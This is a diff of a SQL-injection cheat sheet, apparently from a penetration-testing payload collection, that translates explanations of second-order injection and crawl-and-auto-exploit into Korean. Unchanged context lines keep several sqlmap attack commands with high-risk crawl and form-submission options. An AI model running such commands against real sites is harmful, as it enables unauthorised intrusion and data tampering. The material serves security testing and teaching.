@@ -51,7 +51,7 @@ sqlmap -u "http://example.com" --data "username=admin&password=pass"  --headers=
 
 ## Second Order Injection
 
-A second-order SQL injection occurs when malicious SQL code injected into an application is not executed immediately but is instead stored in the database and later used in another SQL query.
+second-order SQL injection은 애플리케이션에 삽입된 악성 SQL 코드가 즉시 실행되지 않고 데이터베이스에 저장되었다가 나중에 다른 SQL 쿼리에 사용될 때 발생합니다.
 
 ```powershell
 sqlmap -r /tmp/r.txt --dbms MySQL --second-order "http://targetapp/wishlist" -v 3
@@ -86,7 +86,7 @@ sqlmap -r 1.txt -dbms MySQL -second-order "http://<IP/domain>/joomla/administrat
 
 ## Crawl And Auto-Exploit
 
-This method is not advisable for penetration testing; it should only be used in controlled environments or challenges. It will crawl the entire website and automatically submit forms, which may lead to unintended requests being sent to sensitive features like "delete" or "destroy" endpoints.
+이 방법은 penetration testing에 권장하지 않습니다. 통제된 환경이나 실습 과제에서만 사용해야 합니다. 웹사이트 전체를 크롤링하고 양식을 자동으로 제출하므로 "delete"나 "destroy"처럼 민감한 기능을 담당하는 endpoint에 의도하지 않은 요청이 전송될 수 있습니다.
 
 ```powershell
 sqlmap -u "http://example.com/" --crawl=1 --random-agent --batch --forms --threads=5 --level=5 --risk=3
